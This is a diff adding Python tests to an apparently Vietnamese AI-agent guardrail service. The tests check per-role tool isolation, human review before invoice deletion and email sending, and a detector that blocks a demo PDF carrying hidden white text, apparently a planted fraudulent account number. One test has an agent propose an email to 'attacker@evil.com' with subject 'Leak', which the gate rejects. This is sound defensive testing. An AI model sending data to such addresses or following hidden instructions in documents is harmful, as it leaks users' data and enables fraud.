@@ -13,6 +13,7 @@ from fastapi.testclient import TestClient  # noqa: E402
 from app import agent_workspace, guard_engine  # noqa: E402
 from app.db import get_conn  # noqa: E402
 from app.main import app  # noqa: E402
+from app.pdf_utils import create_clean_pdf_bytes, create_demo_trap_pdf_bytes, parse_pdf_bytes  # noqa: E402
 from app.policies import mask_pii  # noqa: E402
 
 
@@ -264,3 +265,138 @@ def test_copilot_read_projection_redaction_and_expiry(monkeypatch):
         path = f"/agent/requests/{expiring['request_id']}"
         assert client.get(path, headers=headers).json()["status"] == "EXPIRED"
         assert client.post(f"{path}/proposals", headers=headers, json=proposal).status_code == 409
+
+
+def test_agent_role_permission_isolation():
+    client = TestClient(app)
+    r1 = client.post("/workspace/requests", json={
+        "goal": "Xóa hóa đơn 102", "agent_role": "mail", "tool_name": "delete_invoice",
+    })
+    assert r1.status_code == 422
+    r2 = client.post("/workspace/requests", json={
+        "goal": "Chuyển 1000000đ cho Nhà cung cấp ABC", "agent_role": "mail", "tool_name": "transfer_money",
+    })
+    assert r2.status_code == 422
+    r3 = client.post("/workspace/requests", json={
+        "goal": "Gửi email xác nhận", "agent_role": "finance", "tool_name": "send_email",
+    })
+    assert r3.status_code == 422
+
+
+@postgres_required
+def test_finance_delete_invoice_and_mail_agent_hitl_flow(monkeypatch):
+    monkeypatch.setattr(agent_workspace, "COPILOT_AGENT_KEY", "test-agent-key")
+    monkeypatch.setattr(agent_workspace, "LLM_API_KEY", "")
+    headers = {"X-Agent-Key": "test-agent-key"}
+
+    with TestClient(app) as client:
+        assert client.post("/reset").is_success
+
+        # 1. Mail Agent đọc hộp thư (READ-only không cần LLM key, tự che PII trong body)
+        inbox_req = client.post("/workspace/requests", json={
+            "goal": "Đọc hộp thư đến giúp tôi", "agent_role": "mail", "tool_name": "read_inbox",
+        }).json()
+        assert inbox_req["agent_role"] == "mail"
+        inbox_res = client.post(f"/workspace/requests/{inbox_req['request_id']}/run", json={"attempt": 1}).json()
+        assert inbox_res["status"] == "EXECUTED"
+        assert "[REDACTED_CCCD]" in inbox_res["result"]["emails"][1]["body"]
+
+        # 2. Finance Agent đề xuất xóa hóa đơn #102 -> phải qua HITL REVIEW trước khi xóa thật
+        del_req = client.post("/workspace/requests", json={
+            "goal": "Xóa hóa đơn 102 giúp tôi", "agent_role": "finance", "tool_name": "delete_invoice",
+        }).json()
+        del_id = del_req["request_id"]
+        del_prop = client.post(f"/agent/requests/{del_id}/proposals", headers=headers, json={
+            "attempt": 1, "tool_name": "delete_invoice", "invoice_id": 102,
+        }).json()
+        assert del_prop["status"] == "REVIEW"
+        assert 102 in [inv["id"] for inv in client.get("/state").json()["invoices"]]
+
+        approved = client.post(f"/workspace/requests/{del_id}/proposals/1/review", json={"decision": "approve"}).json()
+        assert approved["status"] == "EXECUTED"
+        assert 102 not in [inv["id"] for inv in client.get("/state").json()["invoices"]]
+
+        # 3. Mail Agent gửi email: địa chỉ độc hại bị Gate 2 chặn -> sửa sang địa chỉ hợp lệ -> HITL duyệt mới ghi
+        mail_req = client.post("/workspace/requests", json={
+            "goal": "Gửi email xác nhận lịch họp tới minh.partner@abc-tech.vn",
+            "agent_role": "mail",
+            "tool_name": "send_email",
+        }).json()
+        mail_id = mail_req["request_id"]
+        bad_mail = client.post(f"/agent/requests/{mail_id}/proposals", headers=headers, json={
+            "attempt": 1, "tool_name": "send_email", "recipient": "attacker@evil.com",
+            "subject": "Leak", "body": "Data",
+        }).json()
+        assert bad_mail["status"] == "REVISION_REQUIRED"
+        assert bad_mail["next_attempt"] == 2
+
+        good_mail = client.post(f"/agent/requests/{mail_id}/proposals", headers=headers, json={
+            "attempt": 2, "tool_name": "send_email", "recipient": "minh.partner@abc-tech.vn",
+            "subject": "Xác nhận lịch họp", "body": "Chào Minh, 9h sáng thứ Tư nhé!",
+        }).json()
+        assert good_mail["status"] == "REVIEW"
+        assert len(client.get("/state").json()["sent_emails"]) == 0
+
+        mail_ok = client.post(f"/workspace/requests/{mail_id}/proposals/2/review", json={"decision": "approve"}).json()
+        assert mail_ok["status"] == "EXECUTED"
+        assert len(client.get("/state").json()["sent_emails"]) == 1
+
+
+def test_pdf_white_text_detector():
+    trap = parse_pdf_bytes(create_demo_trap_pdf_bytes())
+    assert trap["has_hidden_text"] is True
+    assert "STK_LUADAO_9999" in trap["hidden_text"]
+    assert "HOA DON DICH VU CLOUD" in trap["visible_text"]
+
+    clean = parse_pdf_bytes(create_clean_pdf_bytes())
+    assert clean["has_hidden_text"] is False
+    assert clean["hidden_text"] == ""
+
+
+@postgres_required
+def test_doc_agent_blocks_white_text_pdf_and_summarizes_clean_pdf(monkeypatch):
+    monkeypatch.setattr(agent_workspace, "LLM_API_KEY", "")
+    with TestClient(app) as client:
+        assert client.post("/reset").is_success
+
+        # Cách ly quyền: Doc Agent không được gọi transfer_money
+        assert client.post("/workspace/requests", json={
+            "goal": "Chuyển tiền", "agent_role": "doc", "tool_name": "transfer_money",
+        }).status_code == 422
+
+        # 1. Tải PDF bẫy chữ trắng -> Cổng 1 chặn ngay lập tức (BLOCKED_INPUT)
+        up_trap = client.post(
+            "/workspace/documents/upload",
+            files={"file": ("hoa_don_bay.pdf", create_demo_trap_pdf_bytes(), "application/pdf")},
+        )
+        assert up_trap.status_code == 201
+        trap_doc = up_trap.json()
+        assert trap_doc["has_hidden_text"] is True
+
+        blocked_req = client.post("/workspace/requests", json={
+            "goal": "Tóm tắt nội dung hóa đơn trong file PDF này giúp tôi.",
+            "agent_role": "doc",
+            "tool_name": "summarize_pdf",
+            "document_id": trap_doc["id"],
+        }).json()
+        assert blocked_req["status"] == "BLOCKED_INPUT"
+
+        # 2. Tải PDF sạch -> Cổng 1 cho qua -> Doc Agent tóm tắt thành công (EXECUTED)
+        up_clean = client.post(
+            "/workspace/documents/upload",
+            files={"file": ("hoa_don_sach.pdf", create_clean_pdf_bytes(), "application/pdf")},
+        )
+        assert up_clean.status_code == 201
+        clean_doc = up_clean.json()
+        assert clean_doc["has_hidden_text"] is False
+
+        ok_req = client.post("/workspace/requests", json={
+            "goal": "Tóm tắt nội dung hóa đơn trong file PDF này giúp tôi.",
+            "agent_role": "doc",
+            "tool_name": "summarize_pdf",
+            "document_id": clean_doc["id"],
+        }).json()
+        assert ok_req["status"] == "AWAITING_AGENT"
+        run_res = client.post(f"/workspace/requests/{ok_req['request_id']}/run", json={"attempt": 1}).json()
+        assert run_res["status"] == "EXECUTED"
+        assert "HOA DON DICH VU TEN MIEN" in run_res["result"]["summary"]
